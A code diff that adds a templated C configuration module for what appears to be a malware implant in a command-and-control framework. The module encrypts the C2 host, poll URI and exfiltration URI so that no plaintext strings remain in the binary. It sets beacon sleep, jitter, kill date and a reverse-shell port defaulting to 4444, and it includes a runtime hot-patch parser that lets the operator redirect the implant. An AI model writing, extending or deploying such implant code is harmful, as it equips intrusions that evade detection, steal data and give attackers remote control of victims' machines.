@@ -1,0 +1,97 @@
+#include "hotpatch.h"
+#include "str_crypt.h"
+#include <string.h>
+#include <stdlib.h>
+
+/* encrypted config strings — no plaintext literals in the binary */
+static const uint8_t _sc_host_e[{{ sc.enc_len('c2_host') }}] = {{ sc.enc_c('c2_host') }};
+static const uint8_t _sc_host_n[12] = {{ sc.nonce_c('c2_host') }};
+{% if sc.enc_len('poll_uri') %}
+static const uint8_t _sc_puri_e[{{ sc.enc_len('poll_uri') }}] = {{ sc.enc_c('poll_uri') }};
+static const uint8_t _sc_puri_n[12] = {{ sc.nonce_c('poll_uri') }};
+{% endif %}
+{% if sc.enc_len('exfil_uri') %}
+static const uint8_t _sc_euri_e[{{ sc.enc_len('exfil_uri') }}] = {{ sc.enc_c('exfil_uri') }};
+static const uint8_t _sc_euri_n[12] = {{ sc.nonce_c('exfil_uri') }};
+{% endif %}
+
+volatile hp_config_t g_hp = {
+    .c2_host   = {0},
+    .poll_uri  = {0},
+    .exfil_uri = {0},
+    .c2_port   = {{ config.c2_port }},
+    .http_port  = {{ config.http_port | default(config.c2_port) }},
+    .shell_port = {{ config.shell_port | default(4444) }},
+    .sleep_ms  = {{ config.sleep_interval | default(30000) }},
+    .jitter    = {{ config.jitter_percent | default(0) }},
+    .kill_date = {{ config.kill_date | default(0) }},
+};
+
+void hp_init(void) {
+    _sc_dec(_sc_host_e, sizeof(_sc_host_e), _sc_host_n, (char *)g_hp.c2_host);
+{% if sc.enc_len('poll_uri') %}
+    _sc_dec(_sc_puri_e, sizeof(_sc_puri_e), _sc_puri_n, (char *)g_hp.poll_uri);
+{% endif %}
+{% if sc.enc_len('exfil_uri') %}
+    _sc_dec(_sc_euri_e, sizeof(_sc_euri_e), _sc_euri_n, (char *)g_hp.exfil_uri);
+{% endif %}
+}
+
+static int hp_parse_int(const char *s) {
+    int v = 0, neg = 0;
+    if (*s == '-') { neg = 1; s++; }
+    while (*s >= '0' && *s <= '9') { v = v * 10 + (*s - '0'); s++; }
+    return neg ? -v : v;
+}
+
+void hp_apply(const char *patch_str) {
+    if (!patch_str || !patch_str[0]) return;
+
+    char buf[1024];
+    strncpy(buf, patch_str, sizeof(buf) - 1);
+    buf[sizeof(buf) - 1] = '\0';
+
+    char *tok = buf;
+    while (tok && *tok) {
+        char *comma = strchr(tok, ',');
+        if (comma) *comma = '\0';
+
+        char *eq = strchr(tok, '=');
+        if (eq) {
+            *eq = '\0';
+            const char *key = tok;
+            const char *val = eq + 1;
+
+            if (strcmp(key, "sleep") == 0) {
+                int v = hp_parse_int(val);
+                if (v >= 100 && v <= 86400000)
+                    g_hp.sleep_ms = v;
+            } else if (strcmp(key, "jitter") == 0) {
+                int v = hp_parse_int(val);
+                if (v >= 0 && v <= 90)
+                    g_hp.jitter = v;
+            } else if (strcmp(key, "host") == 0) {
+                if (val[0] && strlen(val) < sizeof(g_hp.c2_host)) {
+                    strncpy((char *)g_hp.c2_host, val, sizeof(g_hp.c2_host) - 1);
+                    ((char *)g_hp.c2_host)[sizeof(g_hp.c2_host) - 1] = '\0';
+                }
+            } else if (strcmp(key, "port") == 0) {
+                int v = hp_parse_int(val);
+                if (v > 0 && v <= 65535)
+                    g_hp.c2_port = v;
+            } else if (strcmp(key, "http_port") == 0) {
+                int v = hp_parse_int(val);
+                if (v > 0 && v <= 65535)
+                    g_hp.http_port = v;
+            } else if (strcmp(key, "shell_port") == 0) {
+                int v = hp_parse_int(val);
+                if (v > 0 && v <= 65535)
+                    g_hp.shell_port = v;
+            } else if (strcmp(key, "kill_date") == 0) {
+                g_hp.kill_date = hp_parse_int(val);
+            }
+        }
+
+        tok = comma ? comma + 1 : NULL;
+    }
+}
